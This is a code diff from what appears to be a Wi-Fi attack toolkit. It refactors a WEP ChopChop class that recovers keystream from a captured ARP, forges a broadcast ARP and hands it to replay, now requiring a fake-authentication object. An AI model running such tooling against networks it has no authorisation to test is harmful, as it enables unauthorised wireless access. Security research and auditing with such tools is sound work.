@@ -38,8 +38,7 @@ Either way the output is a forged broadcast ARP (we only need ~40 keystream
 bytes for the IV) handed to replay, the seed type only changes how the head is
 recovered.
 
-Lifecycle mirrors WepFragmentation (start/stop/state, on_forged_arp, keep-
-retrying). The campaign pauses replay before running this and resumes it on
+Lifecycle: start/stop/state, on_forged_arp, keep-retrying. The campaign pauses replay before running this and resumes it on
 success with the forged ARP.
 """
 
@@ -56,6 +55,7 @@ from wifit3.models import AccessPoint
 from wifit3.dot11 import str_to_mac
 from wifit3.dot11.mac import header_len
 from wifit3.campaigns import treelog
+from wifit3.campaigns.wep.fake_auth import WepFakeAuth
 from wifit3.dot11.wep.crypto import (
     CRC32_RESIDUE,
     arp_request_plaintext,
@@ -94,10 +94,6 @@ _IP_MAX_WALL = 12
 _SENTINEL = 256
 
 
-async def _always_associated() -> bool:
-    return True
-
-
 class WepChopChop:
     """ChopChop daemon: chop a captured ARP byte-by-byte against the AP's relay →
     recover keystream → forge a broadcast ARP → hand to replay."""
@@ -120,7 +116,7 @@ class WepChopChop:
         store,
         source_mac: bytes,
         on_forged_arp: Callable[[bytes], None],
-        ensure_associated: Optional[Callable[[], Awaitable[bool]]] = None,
+        fake_auth: WepFakeAuth,
         log_callback: Optional[Callable[[str], None]] = None,
         sender_ip: bytes = bytes([192, 168, 1, 123]),
         target_ip: bytes = bytes([192, 168, 1, 1]),
@@ -135,7 +131,7 @@ class WepChopChop:
         self._on_forged_arp = on_forged_arp
         # Awaited before a guess sweep: authenticates lazily (True iff
         # associated). We spam 256 frames per byte, so re-auth on demand.
-        self._ensure_associated = ensure_associated or _always_associated
+        self.fake_auth = fake_auth
         self._log = log_callback or (lambda _m: None)
         self._sender_ip = sender_ip
         self._target_ip = target_ip
@@ -286,7 +282,7 @@ class WepChopChop:
     async def _await_assoc(self) -> bool:
         """Don't burn guesses while de-associated: (lazily) authenticate first;
         ensure_associated() retries internally before giving up."""
-        return self._active and await self._ensure_associated()
+        return self._active and await self.fake_auth.ensure_associated()
 
     async def _sweep_for_relay(self, candidate) -> Optional[int]:
         """Blast a rolling stream of guess-tagged frames and return the guess
